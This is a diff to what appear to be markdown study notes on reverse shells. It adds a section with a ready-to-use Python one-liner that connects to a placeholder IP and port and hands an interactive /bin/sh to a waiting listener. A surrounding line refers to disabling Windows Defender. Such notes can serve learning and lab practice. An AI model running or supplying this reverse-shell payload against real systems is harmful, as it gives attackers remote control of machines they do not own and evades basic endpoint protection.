@@ -51,4 +51,8 @@ Windows Defender will block this by default, so we need to disable it by going t
 ![image](https://user-images.githubusercontent.com/31737046/138907620-c5867719-eb0a-47cc-a5ac-bb49416b4ba1.png)
 
 ## Python Reverse Shell
-
+We can also utilize Python to start up reverse shells, using some links found online, I was able to generate this as a one liner that would start up one half of the NetCat process:
+```
+python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("<ip>",<port>));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+```
+Make sure that there is a listener, and the one-liner should connect you to the machine. 
